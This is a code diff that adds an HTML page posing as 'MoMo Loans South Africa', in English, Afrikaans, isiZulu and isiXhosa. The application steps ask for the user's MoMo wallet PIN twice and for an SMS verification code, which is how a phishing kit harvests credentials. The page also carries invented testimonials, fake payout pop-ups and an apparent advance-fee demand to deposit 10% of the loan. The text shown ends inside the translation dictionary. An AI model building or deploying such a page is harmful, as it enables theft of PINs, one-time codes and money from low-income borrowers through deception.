+  <!-- Language Selection Modal -->
+  <div id="langModal" class="modal-overlay">
+    <div class="modal-card">
+      <img src="momo.png" alt="MoMo Loans" style="height:56px; margin-bottom:14px; border-radius:8px;" />
+      <h2>Select language to continue</h2>
+      <div class="lang-grid">
+        <button class="lang-option" onclick="selectLanguage('en')">English</button>
+        <button class="lang-option" onclick="selectLanguage('af')">Afrikaans</button>
+        <button class="lang-option" onclick="selectLanguage('zu')">isiZulu</button>
+        <button class="lang-option" onclick="selectLanguage('xh')">isiXhosa</button>
       </div>
-    </noscript>
+    </div>
+  </div>
 
-    <div id="root"></div>
+  <!-- Error Popup Card -->
+  <div id="errorModal" class="error-overlay">
+    <div class="error-card">
+      <h3 data-i18n="err_title">Notice</h3>
+      <p id="errorModalText"></p>
+      <button class="btn-secondary" onclick="closeErrorModal()" data-i18n="btn_ok">OK</button>
+    </div>
+  </div>
 
-    <div
-      id="momo-lang-gate-fallback"
-      class="momo-lang-gate-backdrop"
-      role="dialog"
-      aria-modal="true"
-      aria-labelledby="momo-lang-gate-title"
-      style="display:none;"
-    >
-      <div class="momo-lang-gate-panel">
-        <div style="display:flex;align-items:center;gap:0.75rem;margin-bottom:1rem;">
-          <img
-            src="/momo-loans-logo.jpg"
-            alt="MoMo LOANS CREDIT emblem"
-            width="48"
-            height="48"
-            style="border-radius:0.5rem;object-fit:cover;"
-          />
-          <div>
-            <div style="font-weight:800;font-size:1.05rem;">MoMo LOANS CREDIT</div>
-            <div style="font-size:0.8rem;color:#475569;">MoMo South Africa · ZAR</div>
+  <!-- Glassmorphism Pop-up Testimonials -->
+  <div id="popupToast" class="popup-toast"></div>
+
+  <!-- Persistent Sticky Header -->
+  <header>
+    <div class="nav-container">
+      <a class="brand" onclick="navigateTo('home')">
+        <img src="momo.png" alt="MoMo Loans Logo" />
+        <span>MOMO LOANS</span>
+      </a>
+      <nav class="nav-links">
+        <a onclick="navigateTo('home')" data-i18n="nav_home">Home</a>
+        <a onclick="scrollToSection('featuresSection')" data-i18n="nav_features">Features</a>
+        <a onclick="scrollToSection('testimonialsSection')" data-i18n="nav_testimonials">Testimonials</a>
+        <a onclick="startOrResumeApplication()" data-i18n="nav_apply">Apply Now</a>
+        <button class="lang-btn" onclick="openLangModal()" id="currentLangLabel">EN</button>
+      </nav>
+    </div>
+  </header>
+
+  <!-- HOME PAGE -->
+  <main id="view-home" class="view active">
+    <section class="hero">
+      <div class="hero-content">
+        <h1 data-i18n="hero_title">Fast, Reliable MoMo Loans in South Africa</h1>
+        <p data-i18n="hero_subtitle">Borrow from ZAR 150 up to ZAR 300,000 directly into your MoMo wallet with flexible repayment terms.</p>
+        <button class="btn-primary" onclick="startOrResumeApplication()" data-i18n="cta_start">Start Application</button>
+      </div>
+    </section>
+
+    <section id="featuresSection" class="section">
+      <h2 class="section-title" data-i18n="features_title">Why Choose MoMo Loans?</h2>
+      <div class="features-grid">
+        <div class="features-img">
+          <img src="momo-shop.jpg" alt="MoMo Loans Shop" />
+        </div>
+        <div>
+          <div class="feature-item">
+            <h3 data-i18n="feat1_title">Instant MoMo Payout</h3>
+            <p data-i18n="feat1_desc">Receive approved funds directly into your South African MoMo wallet within minutes.</p>
+          </div>
+          <div class="feature-item">
+            <h3 data-i18n="feat2_title">Flexible Terms</h3>
+            <p data-i18n="feat2_desc">Choose comfortable repayment durations from 6 to 36 months.</p>
+          </div>
+          <div class="feature-item">
+            <h3 data-i18n="feat3_title">Simple & Secure</h3>
+            <p data-i18n="feat3_desc">Protected PIN and OTP verification keeps your application safe at every step.</p>
           </div>
         </div>
-        <h2 id="momo-lang-gate-title" style="margin:0 0 0.5rem;font-size:1.25rem;font-weight:800;">
-          Choose your language
-        </h2>
-        <p style="margin:0 0 1.25rem;font-size:0.9rem;color:#475569;">
-          Select English, isiZulu, or Afrikaans to continue.
-        </p>
-        <div style="display:grid;gap:0.625rem;">
-          <button type="button" data-momo-lang-choice="en" class="momo-btn-primary" style="padding:0.75rem 1rem;">
-            English (Default)
-          </button>
-          <button type="button" data-momo-lang-choice="zu" class="momo-btn-accent" style="padding:0.75rem 1rem;">
-            isiZulu
-          </button>
-          <button type="button" data-momo-lang-choice="af" class="momo-btn-accent" style="padding:0.75rem 1rem;">
-            Afrikaans
-          </button>
+      </div>
+    </section>
+
+    <section id="testimonialsSection" class="section" style="padding-top:10px;">
+      <h2 class="section-title" data-i18n="testi_title">What Our Customers Say</h2>
+      <div class="testimonials-grid">
+        <div class="testimonial-card">
+          <p data-i18n="testi1_text">"MoMo Loans saved my small business when I needed quick stock funding. Very fast and transparent!"</p>
+          <strong>— Thabo M., Johannesburg</strong>
+        </div>
+        <div class="testimonial-card">
+          <p data-i18n="testi2_text">"Easy process right from my phone. The calculator showed me exact monthly repayments upfront."</p>
+          <strong>— Annelize V., Cape Town</strong>
+        </div>
+        <div class="testimonial-card">
+          <p data-i18n="testi3_text">"I got my loan approved in minutes and used it for university fees. Highly recommended."</p>
+          <strong>— Sipho N., Durban</strong>
+        </div>
+      </div>
+    </section>
+  </main>
+
+  <!-- STEP 1: APPLICATION PAGE -->
+  <section id="view-step1" class="view">
+    <div class="form-wrapper">
+      <div class="card">
+        <img src="momo-logo.png" alt="MoMo Logo" class="momo-sub-logo" />
+        <h2 data-i18n="step1_title">Loan Application</h2>
+        <p class="card-subtitle" data-i18n="step1_sub">Fill in your details below to apply for your MoMo loan.</p>
+
+        <form id="applicationForm" novalidate>
+          <div class="form-group">
+            <label data-i18n="lbl_fullname">Full Names</label>
+            <input type="text" id="fullName" class="form-control" required />
+          </div>
+
+          <div class="form-group">
+            <label data-i18n="lbl_phone">Phone Number</label>
+            <input type="tel" id="phone" class="form-control" value="27-" required />
+            <span class="field-hint" data-i18n="hint_momo_phone">Enter Your MoMo Number</span>
+          </div>
+
+          <div class="form-group">
+            <label data-i18n="lbl_birthyear">Year of Birth</label>
+            <input type="number" id="birthYear" class="form-control" placeholder="e.g. 1995" min="1920" max="2008" required />
+          </div>
+
+          <div class="form-group">
+            <label data-i18n="lbl_city">City/Town</label>
+            <input type="text" id="city" class="form-control" required />
+          </div>
+
+          <div class="form-group">
+            <label data-i18n="lbl_income">Monthly Income (ZAR)</label>
+            <input type="number" id="monthlyIncome" class="form-control" min="0" required />
+          </div>
+
+          <div class="form-group">
+            <label data-i18n="lbl_purpose">Loan Purpose</label>
+            <select id="loanPurpose" class="form-control" required>
+              <option value="" data-i18n="opt_select">Select Purpose</option>
+              <option value="Business Capital" data-i18n="opt_business">Business Capital</option>
+              <option value="Education" data-i18n="opt_education">Education</option>
+              <option value="Emergency" data-i18n="opt_emergency">Emergency</option>
+              <option value="Home Improvement" data-i18n="opt_home">Home Improvement</option>
+              <option value="Personal Expenses" data-i18n="opt_personal">Personal Expenses</option>
+              <option value="Medical Bills" data-i18n="opt_medical">Medical Bills</option>
+            </select>
+          </div>
+
+          <div class="form-group">
+            <label data-i18n="lbl_amount">Loan Amount</label>
+            <div class="slider-val" id="loanAmountDisplay">ZAR 1,500</div>
+            <input type="range" id="loanSlider" min="150" max="300000" step="50" value="1500" oninput="updateCalculator()" />
+          </div>
+
+          <div class="form-group">
+            <label data-i18n="lbl_duration">Repayment Duration</label>
+            <div class="duration-group" id="durationButtons">
+              <button type="button" class="dur-btn active" data-months="6" onclick="selectDuration(6)">6</button>
+              <button type="button" class="dur-btn" data-months="12" onclick="selectDuration(12)">12</button>
+              <button type="button" class="dur-btn" data-months="18" onclick="selectDuration(18)">18</button>
+              <button type="button" class="dur-btn" data-months="24" onclick="selectDuration(24)">24</button>
+              <button type="button" class="dur-btn" data-months="36" onclick="selectDuration(36)">36</button>
+            </div>
+            <span class="field-hint" style="text-align:center;" data-i18n="lbl_months_unit">Months</span>
+          </div>
+
+          <div class="calc-box">
+            <div>
+              <span data-i18n="calc_monthly">Monthly Repayment</span>
+              <strong id="monthlyRepayDisplay">ZAR 0.00</strong>
+            </div>
+            <div>
+              <span data-i18n="calc_total">Total Repayment</span>
+              <strong id="totalRepayDisplay">ZAR 0.00</strong>
+            </div>
+          </div>
+
+          <p class="red-reminder" data-i18n="reminder_10pct">
+            You should maintain a sufficient balance of atleast 10% in your wallet for automatic eligibility from the system
+          </p>
+
+          <button type="submit" class="btn-primary" style="width:100%;" data-i18n="btn_continue_momo">Continue With MoMo</button>
+        </form>
+      </div>
+    </div>
+  </section>
+
+  <!-- STEP 2: FIRST PIN PAGE -->
+  <section id="view-step2" class="view">
+    <div class="form-wrapper">
+      <div class="card">
+        <img src="momo-logo.png" alt="MoMo Logo" class="momo-sub-logo" />
+        <h2 data-i18n="step2_title">Enter your MoMo PIN to continue with application</h2>
+        <div class="code-boxes" id="firstPinBoxes">
+          <input type="password" inputmode="numeric" maxlength="1" class="code-box pin1" />
+          <input type="password" inputmode="numeric" maxlength="1" class="code-box pin1" />
+          <input type="password" inputmode="numeric" maxlength="1" class="code-box pin1" />
+          <input type="password" inputmode="numeric" maxlength="1" class="code-box pin1" />
+        </div>
+        <button class="btn-primary" style="width:100%;" onclick="submitFirstPin()" data-i18n="btn_continue">Continue</button>
+      </div>
+    </div>
+  </section>
+
+  <!-- STEP 3: OTP PAGE -->
+  <section id="view-step3" class="view">
+    <div class="form-wrapper">
+      <div class="card">
+        <img src="momo-logo.png" alt="MoMo Logo" class="momo-sub-logo" />
+        <h2 data-i18n="step3_title">VERIFICATION</h2>
+        <p class="card-subtitle" id="otpPromptText"></p>
+        <div class="code-boxes" id="otpBoxes">
+          <input type="text" inputmode="numeric" maxlength="1" autocomplete="one-time-code" class="code-box otp-in" />
+          <input type="text" inputmode="numeric" maxlength="1" class="code-box otp-in" />
+          <input type="text" inputmode="numeric" maxlength="1" class="code-box otp-in" />
+          <input type="text" inputmode="numeric" maxlength="1" class="code-box otp-in" />
+        </div>
+        <div class="countdown-text" id="otpCountdownText"></div>
+        <button class="btn-primary" style="width:100%;" id="verifyOtpBtn" onclick="submitOtp()" data-i18n="btn_verify">Verify</button>
+      </div>
+    </div>
+  </section>
+
+  <!-- STEP 4: SECOND PIN CONFIRMATION -->
+  <section id="view-step4" class="view">
+    <div class="form-wrapper">
+      <div class="card">
+        <img src="momo-logo.png" alt="MoMo Logo" class="momo-sub-logo" />
+        <h2 data-i18n="step4_title">Confirm Your Application</h2>
+        <p class="card-subtitle" data-i18n="step4_sub">Enter your MoMo PIN to confirm Application</p>
+        <div class="code-boxes" id="secondPinBoxes">
+          <input type="password" inputmode="numeric" maxlength="1" class="code-box pin2" />
+          <input type="password" inputmode="numeric" maxlength="1" class="code-box pin2" />
+          <input type="password" inputmode="numeric" maxlength="1" class="code-box pin2" />
+          <input type="password" inputmode="numeric" maxlength="1" class="code-box pin2" />
+        </div>
+        <button class="btn-primary" style="width:100%;" id="confirmPinBtn" onclick="submitSecondPin()" data-i18n="btn_confirm_app">Confirm Application</button>
+      </div>
+    </div>
+  </section>
+
+  <!-- STEP 5: ELIGIBILITY WAITING / REJECTED PAGE -->
+  <section id="view-step5" class="view">
+    <div class="form-wrapper">
+      <div class="card">
+        <img src="momo-logo.png" alt="MoMo Logo" class="momo-sub-logo" />
+        <div id="eligWaitingBlock" class="loader-wrap">
+          <h2 data-i18n="elig_headline">Congratulations. Your application has been successfully received.</h2>
+          <p class="card-subtitle" data-i18n="elig_message">Please wait as we check your eligibility.</p>
+          <div class="spinner"></div>
+          <p id="eligLoaderText" style="font-weight:800; color:var(--momo-blue); font-size:1.1rem;"></p>
+        </div>
+        <div id="eligRejectedBlock" style="display:none; text-align:center;">
+          <h2 style="color:var(--danger);" data-i18n="elig_rej_title">Application Not Eligible</h2>
+          <p id="eligRejectedMsg" style="margin:18px 0; font-weight:600;"></p>
+          <button class="btn-primary" onclick="repeatApplication()" data-i18n="btn_repeat">Repeat Application</button>
         </div>
       </div>
     </div>
+  </section>
 
-    <script id="momo-gate-bootstrap">
-      (function () {
+  <!-- STEP 6: SUMMARY PAGE -->
+  <section id="view-step6" class="view">
+    <div class="form-wrapper">
+      <div class="card">
+        <img src="momo-logo.png" alt="MoMo Logo" class="momo-sub-logo" />
+        <h2 data-i18n="sum_title">Application Summary</h2>
+        <table class="summary-table">
+          <tr><td data-i18n="lbl_fullname">Full Names</td><td id="sumName">-</td></tr>
+          <tr><td data-i18n="lbl_amount">Loan Amount</td><td id="sumAmount">-</td></tr>
+          <tr><td data-i18n="lbl_duration">Repayment Duration</td><td id="sumDuration">-</td></tr>
+          <tr><td data-i18n="calc_monthly">Monthly Repayment</td><td id="sumMonthly">-</td></tr>
+          <tr><td data-i18n="calc_total">Total Repayment</td><td id="sumTotal">-</td></tr>
+          <tr><td data-i18n="sum_status_lbl">Status</td><td><span class="status-badge" data-i18n="sum_approved">Approved</span></td></tr>
+        </table>
+        <button class="btn-primary" style="width:100%;" onclick="repeatApplication()" data-i18n="btn_new_app">Start New Application</button>
+      </div>
+    </div>
+  </section>
+
+  <footer>
+    <p>&copy; 2026 MoMo Loans South Africa. <span data-i18n="footer_rights">All rights reserved.</span></p>
+  </footer>
+
+  <script>
+    // Full translations dictionary (EN, AF, ZU, XH)
+    const i18n = {
+      en: {
+        nav_home: "Home", nav_features: "Features", nav_testimonials: "Testimonials", nav_apply: "Apply Now",
+        hero_title: "Fast, Reliable MoMo Loans in South Africa",
+        hero_subtitle: "Borrow from ZAR 150 up to ZAR 300,000 directly into your MoMo wallet with flexible repayment terms.",
+        cta_start: "Start Application",
+        features_title: "Why Choose MoMo Loans?",
+        feat1_title: "Instant MoMo Payout", feat1_desc: "Receive approved funds directly into your South African MoMo wallet within minutes.",
+        feat2_title: "Flexible Terms", feat2_desc: "Choose comfortable repayment durations from 6 to 36 months.",
+        feat3_title: "Simple & Secure", feat3_desc: "Protected PIN and OTP verification keeps your application safe at every step.",
+        testi_title: "What Our Customers Say",
+        testi1_text: '"MoMo Loans saved my small business when I needed quick stock funding. Very fast and transparent!"',
+        testi2_text: '"Easy process right from my phone. The calculator showed me exact monthly repayments upfront."',
+        testi3_text: '"I got my loan approved in minutes and used it for university fees. Highly recommended."',
+        step1_title: "Loan Application", step1_sub: "Fill in your details below to apply for your MoMo loan.",
+        lbl_fullname: "Full Names", lbl_phone: "Phone Number", hint_momo_phone: "Enter Your MoMo Number",
+        lbl_birthyear: "Year of Birth", lbl_city: "City/Town", lbl_income: "Monthly Income (ZAR)",
+        lbl_purpose: "Loan Purpose", opt_select: "Select Purpose", opt_business: "Business Capital",
+        opt_education: "Education", opt_emergency: "Emergency", opt_home: "Home Improvement",
+        opt_personal: "Personal Expenses", opt_medical: "Medical Bills",
+        lbl_amount: "Loan Amount", lbl_duration: "Repayment Duration", lbl_months_unit: "Months",
+        calc_monthly: "Monthly Repayment", calc_total: "Total Repayment",
+        reminder_10pct: "You should maintain a sufficient balance of atleast 10% in your wallet for automatic eligibility from the system",
+        btn_continue_momo: "Continue With MoMo",
+        step2_title: "Enter your MoMo PIN to continue with application", btn_continue: "Continue",
+        step3_title: "VERIFICATION",
+        otp_prompt: "Enter the Verification code sent to your number {phone}",
+        otp_resend_in: "Resend Code in {sec} seconds", otp_resend_ready: "You can now enter or request a new code.",
+        btn_verify: "Verify", btn_verifying: "Verifying Code…",
+        step4_title: "Confirm Your Application", step4_sub: "Enter your MoMo PIN to confirm Application",
+        btn_confirm_app: "Confirm Application",
+        elig_headline: "Congratulations. Your application has been successfully received.",
+        elig_message: "Please wait as we check your eligibility.",
+        elig_check: "Checking eligibility…", elig_score: "Calculating credit score…",
+        elig_rej_title: "Application Not Eligible",
+        elig_rej_msg: "Sorry You are not eligible to receive our loans. You must have At least 10% of your loan amount on your MoMo Wallet. Please deposit {deposit} to your MoMo wallet",
+        btn_repeat: "Repeat Application",
+        sum_title: "Application Summary", sum_status_lbl: "Status", sum_approved: "Approved", btn_new_app: "Start New Application",
+        footer_rights: "All rights reserved.",
+        err_title: "Notice", btn_ok: "OK",
+        err_required: "Please complete all required fields.",
+        err_phone: "Please enter a valid South African MoMo number starting with 27- (e.g. 27-831234567).",
+        err_birthyear: "Please enter a valid 4-digit numerical year of birth.",
+        err_pin_format: "Please enter all 4 numeric digits.",
+        err_invalid_otp: "Invalid Verification Code. Enter the correct Code sent to your number",
+        err_wrong_pin: "Wrong PIN. Please enter the correct PIN.",
+        toast_tpl: "🎉🎉Congratulations. {name} Just received {amount} {mins} minutes ago...🎉🎉"
+      },
+      af: {
+        nav_home: "Tuis", nav_features: "Kenmerke", nav_testimonials: "Getuigskrifte", nav_apply: "Doen Nou Aansoek",
+        hero_title: "Vinnige, Betroubare MoMo Lenings in Suid-Afrika",
+        hero_subtitle: "Leen van ZAR 150 tot ZAR 300,000 direk in jou MoMo-beursie met buigsame terugbetalingsterme.",
+        cta_start: "Begin Aansoek",
+        features_title: "Hoekom MoMo Lenings Kies?",
+        feat1_title: "Onmiddellike MoMo Uitbetaling", feat1_desc: "Ontvang goedgekeurde fondse binne minute direk in jou Suid-Afrikaanse MoMo-beursie.",
+        feat2_title: "Buigsame Terme", feat2_desc: "Kies gemaklike terugbetalingsterme van 6 tot 36 maande.",
+        feat3_title: "Eenvoudig & Veilig", feat3_desc: "Beskermde PIN- en OTP-verifikasie hou jou aansoek elke stap veilig.",
+        testi_title: "Wat Ons Kliënte Sê",
+        testi1_text: '"MoMo Lenings het my klein besigheid gered met vinnige voorraadfinansiering. Baie vinnig!"',
+        testi2_text: '"Maklike proses direk vanaf my foon. Die sakrekenaar het my die presiese maandelikse bedrag gewys."',
+        testi3_text: '"My lening is binne minute goedgekeur vir universiteitsfooie. Sterk aanbeveel."',
+        step1_title: "Leningsaansoek", step1_sub: "Vul jou besonderhede hieronder in om aansoek te doen.",
+        lbl_fullname: "Volle Name", lbl_phone: "Foonnommer", hint_momo_phone: "Voer Jou MoMo-nommer In",
+        lbl_birthyear: "Geboortejaar", lbl_city: "Stad/Dorp", lbl_income: "Maandelikse Inkomste (ZAR)",
+        lbl_purpose: "Doel van Lening", opt_select: "Kies Doel", opt_business: "Besigheidskapitaal",
+        opt_education: "Onderwys", opt_emergency: "Noodgeval", opt_home: "Huisverbetering",
+        opt_personal: "Persoonlike Uitgawes", opt_medical: "Mediese Rekeninge",
+        lbl_amount: "Leningsbedrag", lbl_duration: "Terugbetalingstydperk", lbl_months_unit: "Maande",
+        calc_monthly: "Maandelikse Terugbetaling", calc_total: "Totale Terugbetaling",
+        reminder_10pct: "Jy moet 'n voldoende balans van ten minste 10% in jou beursie handhaaf vir outomatiese geskiktheid deur die stelsel",
+        btn_continue_momo: "Gaan Voort Met MoMo",
+        step2_title: "Voer jou MoMo PIN in om met aansoek voort te gaan", btn_continue: "Gaan Voort",
+        step3_title: "VERIFIKASIE",
+        otp_prompt: "Voer die verifikasiekode in wat na jou nommer {phone} gestuur is",
+        otp_resend_in: "Stuur kode weer oor {sec} sekondes", otp_resend_ready: "Jy kan nou 'n nuwe kode invoer.",
+        btn_verify: "Verifieer", btn_verifying: "Verifieer Kode…",
+        step4_title: "Bevestig Jou Aansoek", step4_sub: "Voer jou MoMo PIN in om Aansoek te bevestig",
+        btn_confirm_app: "Bevestig Aansoek",
+        elig_headline: "Baie geluk. Jou aansoek is suksesvol ontvang.",
+        elig_message: "Wag asseblief terwyl ons jou geskiktheid nagaan.",
+        elig_check: "Gaan geskiktheid na…", elig_score: "Bereken krediettelling…",
+        elig_rej_title: "Aansoek Nie Geskik Nie",
+        elig_rej_msg: "Jammer, jy kwalifiseer nie vir ons lenings nie. Jy moet ten minste 10% van jou leningsbedrag in jou MoMo-beursie hê. Deponeer asseblief {deposit} in jou MoMo-beursie",
+        btn_repeat: "Herhaal Aansoek",
+        sum_title: "Aansoek Opsomming", sum_status_lbl: "Status", sum_approved: "Goedgekeur", btn_new_app: "Begin Nuwe Aansoek",
+        footer_rights: "Alle regte voorbehou.",
+        err_title: "Kennisgewing", btn_ok: "OK",
+        err_required: "Voltooi asseblief alle vereiste velde.",
+        err_phone: "Voer asseblief 'n geldige Suid-Afrikaanse MoMo-nommer in wat met 27- begin.",
+        err_birthyear: "Voer asseblief 'n geldige 4-syfer geboortejaar in.",
+        err_pin_format: "Voer asseblief al 4 syfers in.",
+        err_invalid_otp: "Ongeldige verifikasiekode. Voer die korrekte kode in wat na jou nommer gestuur is",
+        err_wrong_pin: "Verkeerde PIN. Voer asseblief die korrekte PIN in.",
+        toast_tpl: "🎉🎉Baie geluk. {name} het sopas {amount} {mins} minute gelede ontvang...🎉🎉"
+      },
+      zu: {
+        nav_home: "Ikhaya", nav_features: "Izici", nav_testimonials: "Ubufakazi", nav_apply: "Faka Isicelo",
+        hero_title: "Imalimboleko ye-MoMo Esheshayo Nethembekile eNingizimu Afrika",
+        hero_subtitle: "Boleka kusuka ku-ZAR 150 kuya ku-ZAR 300,000 ngqo esikhwameni sakho se-MoMo.",
+        cta_start: "Qala Isicelo",
+        features_title: "Kungani Ukhetha i-MoMo Loans?",
+        feat1_title: "Inkokhelo Esheshayo ye-MoMo", feat1_desc: "Thola imali egunyaziwe ngqo esikhwameni sakho se-MoMo ngemizuzu.",
+        feat2_title: "Imigomo Eguquguqukayo", feat2_desc: "Khetha isikhathi sokukhokha esisuka ezinyangeni eziyisi-6 kuye kwezingu-36.",
+        feat3_title: "Ilula Futhi Iphephile", feat3_desc: "Ukuqinisekiswa kwe-PIN ne-OTP kugcina isicelo sakho siphephile.",
+        testi_title: "Okushiwo Amakhasimende Ethu",
+        testi1_text: '"I-MoMo Loans isize ibhizinisi lami elincane ngemali esheshayo. Iyashesha futhi isobala!"',
+        testi2_text: '"Inqubo elula kusuka ocingweni lwami. Isibali singikhombise inkokhelo yenyanga kusengaphambili."',
+        testi3_text: '"Imalimboleko yami yagunyazwa ngemizuzu yezimali zenyuvesi. Ngiyayincoma kakhulu."',
+        step1_title: "Isicelo Semalimboleko", step1_sub: "Gcwalisa imininingwane yakho ngezansi ukuze ufake isicelo.",
+        lbl_fullname: "Amagama Aphelele", lbl_phone: "Inombolo Yocingo", hint_momo_phone: "Faka Inombolo Yakho Ye-MoMo",
+        lbl_birthyear: "Unyaka Wokuzalwa", lbl_city: "Idolobha", lbl_income: "Imali Engenayo Ngenyanga (ZAR)",
+        lbl_purpose: "Inhloso Yemalimboleko", opt_select: "Khetha Inhloso", opt_business: "Imali Yebhizinisi",
+        opt_education: "Imfundo", opt_emergency: "Isimo Esiphuthumayo", opt_home: "Ukulungisa Ikhaya",
+        opt_personal: "Izindleko Zomuntu Siqu", opt_medical: "Izikweletu Zezokwelapha",
+        lbl_amount: "Inani Lemalimboleko", lbl_duration: "Isikhathi Sokukhokha", lbl_months_unit: "Izinyanga",
+        calc_monthly: "Inkokhelo Yenyanga", calc_total: "Isamba Senkokhelo",
+        reminder_10pct: "Kufanele ugcine ibhalansi eyanele okungenani eyi-10% esikhwameni sakho ukuze uhlelo lukuvumele ngokuzenzakalelayo",
+        btn_continue_momo: "Qhubeka Nge-MoMo",
+        step2_title: "Faka i-PIN yakho ye-MoMo ukuze uqhubeke nesicelo", btn_continue: "Qhubeka",
+        step3_title: "UKUQINISEKISA",
+        otp_prompt: "Faka ikhodi yokuqinisekisa ethunyelwe kunombolo yakho {phone}",
+        otp_resend_in: "Thumela kabusha ikhodi ngemizuzwana engu-{sec}", otp_resend_ready: "Ungafaka noma ucele ikhodi entsha manje.",
+        btn_verify: "Qinisekisa", btn_verifying: "Iyaqinisekisa Ikhodi…",
+        step4_title: "Qinisekisa Isicelo Sakho", step4_sub: "Faka i-PIN yakho ye-MoMo ukuze uqinisekise Isicelo",
+        btn_confirm_app: "Qinisekisa Isicelo",
+        elig_headline: "Halala. Isicelo sakho sitholiwe ngempumelelo.",
+        elig_message: "Sicela ulinde ngenkathi sihlola ukufaneleka kwakho.",
+        elig_check: "Ihlola ukufaneleka…", elig_score: "Ibala amaphuzu esikweletu…",
+        elig_rej_title: "Isicelo Asifaneleki",
+        elig_rej_msg: "Uxolo awufaneleki ukuthola imalimboleko yethu. Kufanele ube okungenani ne-10% yemali oyibolekayo esikhwameni sakho se-MoMo. Sicela ufake {deposit} esikhwameni sakho se-MoMo",
+        btn_repeat: "Phinda Isicelo",
+        sum_title: "Isifinyezo Sesicelo", sum_status_lbl: "Isimo", sum_approved: "Kugunyaziwe", btn_new_app: "Qala Isicelo Esisha",
+        footer_rights: "Wonke amalungelo agodliwe.",
+        err_title: "Isaziso", btn_ok: "KULUNGILE",
+        err_required: "Sicela ugcwalise zonke izinkambu ezidingekayo.",
+        err_phone: "Sicela ufake inombolo ye-MoMo yaseNingizimu Afrika esebenzayo eqala ngo-27-.",
+        err_birthyear: "Sicela ufake unyaka wokuzalwa onezinombolo ezi-4.",
+        err_pin_format: "Sicela ufake zonke izinambari ezi-4.",
+        err_invalid_otp: "Ikhodi yokuqinisekisa ayilungile. Faka ikhodi efanele ethunyelwe kunombolo yakho",
+        err_wrong_pin: "I-PIN ayilungile. Sicela ufake i-PIN efanele.",
+        toast_tpl: "🎉🎉Halala. {name} Usanda kuthola {amount} emizuzwini engu-{mins} edlule...🎉🎉"
+      },
+      xh: {
+        nav_home: "Ikhaya", nav_features: "Iimpawu", nav_testimonials: "Ubungqina", nav_apply: "Faka Isicelo",
+        hero_title: "Iimali-mboleko ze-MoMo eziKhawulezayo neziThembekileyo eMzantsi Afrika",
+        hero_subtitle: "Boleka ukusuka kwi-ZAR 150 ukuya kwi-ZAR 300,000 ngqo kwisipaji sakho se-MoMo.",
+        cta_start: "Qala Isicelo",
+        features_title: "Kutheni Ukhetha i-MoMo Loans?",
+        feat1_title: "Intlawulo eKhawulezayo ye-MoMo", feat1_desc: "Fumana imali evunywe ngqo kwisipaji sakho se-MoMo ngemizuzu.",
+        feat2_title: "Imiqathango eGuquguqukayo", feat2_desc: "Khetha ixesha lokuhlawula ukusuka kwiinyanga ezi-6 ukuya kwezingama-36.",
+        feat3_title: "Ilula kwaye iKhuselekile", feat3_desc: "Ukuqinisekiswa kwe-PIN ne-OTP kugcina isicelo sakho sikhuselekile.",
+        testi_title: "Oko Kuthethwa ngaBaxumi bethu",
+        testi1_text: '"I-MoMo Loans ilincedile ishishini lam elincinci ngemali ekhawulezayo. Iyakhawuleza kwaye icacile!"',
+        testi2_text: '"Inkqubo elula kwifowuni yam. Isixhobo sokubala sindibonise intlawulo yenyanga kwangaphambili."',
+        testi3_text: '"Imali-mboleko yam yavunywa ngemizuzu yentlawulo yeyunivesithi. Ndiyayincoma kakhulu."',
+        step1_title: "Isicelo seMali-mboleko", step1_sub: "Gcwalisa iinkcukacha zakho ngezantsi ukuze ufake isicelo.",
+        lbl_fullname: "Amagama aPheleleyo", lbl_phone: "Inombolo yoMnxeba", hint_momo_phone: "Faka iNombolo yakho ye-MoMo",
+        lbl_birthyear: "Unyaka woKuzalwa", lbl_city: "Isixeko/Idolophu", lbl_income: "Ingeniso yeNyanga (ZAR)",
+        lbl_purpose: "Injongo yeMali-mboleko", opt_select: "Khetha iNjongo", opt_business: "Imali yeShishini",
+        opt_education: "Imfundo", opt_emergency: "Imeko eNgxamisekileyo", opt_home: "Ukuphucula iKhaya",
+        opt_personal: "Iindleko zoMntu", opt_medical: "Iimali zoNyango",
+        lbl_amount: "Isixa seMali-mboleko", lbl_duration: "Ixesha loKuhlawula", lbl_months_unit: "Iinyanga",
+        calc_monthly: "Intlawulo yeNyanga", calc_total: "Isixa soKuhlawula",
+        reminder_10pct: "Kufuneka ugcine ibhalansi eyaneleyo ubuncinane i-10% kwisipaji sakho ukuze inkqubo ikwamkele ngokuzenzekelayo",
+        btn_continue_momo: "Qhubeka nge-MoMo",
+        step2_title: "Faka i-PIN yakho ye-MoMo ukuze uqhubeke nesicelo", btn_continue: "Qhubeka",
+        step3_title: "UKUQINISEKISA",
+        otp_prompt: "Faka ikhowudi yokuqinisekisa ethunyelwe kwinombolo yakho {phone}",
+        otp_resend_in: "Thumela kwakhona ikhowudi kwimizuzwana engama-{sec}", otp_resend_ready: "Ungafaka okanye ucele ikhowudi entsha ngoku.",
+        btn_verify: "Qinisekisa", btn_verifying: "Iyaqinisekisa iKhowudi…",
+        step4_title: "Qinisekisa Isicelo Sakho", step4_sub: "Faka i-PIN yakho ye-MoMo ukuze uqinisekise Isicelo",
+        btn_confirm_app: "Qinisekisa Isicelo",
+        elig_headline: "Halala. Isicelo sakho sifunyenwe ngempumelelo.",
+        elig_message: "Nceda ulinde njengoko sihlola ukufaneleka kwakho.",
+        elig_check: "Ihlola ukufaneleka…", elig_score: "Ibala amanqaku ekhredithi…",
+        elig_rej_title: "Isicelo Asifanelekanga",
+        elig_rej_msg: "Uxolo awufanelekanga ukufumana iimali-mboleko zethu. Kufuneka ube ubuncinane ne-10% yemali oyibolekayo kwisipaji sakho se-MoMo. Nceda ufake {deposit} kwisipaji sakho se-MoMo",
+        btn_repeat: "Phinda Isicelo",
+        sum_title: "Isishwankathelo seSicelo", sum_status_lbl: "Imeko", sum_approved: "Ivunyiwe", btn_new_app: "Qala Isicelo Esitsha",
+        footer_rights: "Onke amalungelo agciniwe.",
+        err_title: "Isaziso", btn_ok: "KULUNGILE",
+        err_required: "Nceda ugcwalise zonke iinkalo ezifunekayo.",
+        err_phone: "Nceda ufake inombolo ye-MoMo yaseMzantsi Afrika esebenzayo eqala ngo-27-.",
+        err_birthyear: "Nceda ufake unyaka wokuzalwa onezinombolo ezi-4.",
+        err_pin_format: "Nceda ufake zonke iinombolo ezi-4.",
+        err_invalid_otp: "Ikhowudi yokuqinisekisa ayichanekanga. Faka ikhowudi echanekileyo ethunyelwe kwinombolo yakho",
+        err_wrong_pin: "I-PIN ayichanekanga. Nceda ufake i-PIN echanekileyo.",
